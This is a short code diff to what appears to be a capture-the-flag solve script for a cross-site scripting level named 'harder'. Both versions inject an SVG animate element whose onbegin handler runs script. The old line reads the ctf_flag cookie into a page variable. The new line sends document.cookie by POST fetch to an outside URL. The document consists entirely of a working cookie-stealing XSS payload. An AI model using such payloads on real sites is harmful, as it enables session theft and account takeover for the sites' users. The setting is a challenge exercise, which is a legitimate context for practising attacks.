@@ -1,2 +1,2 @@
 import { createAndVisit } from './solve-common.js';
-await createAndVisit('harder', `<svg><animate onbegin="window.__ctfResult=document.cookie.match(/(?:^|; )ctf_flag=([^;]+)/)?.[1]" attributeName=x>`);
+await createAndVisit('harder', (url) => `<svg><animate onbegin="fetch(${JSON.stringify(url)},{method:'POST',mode:'no-cors',body:document.cookie})" attributeName=x>`);
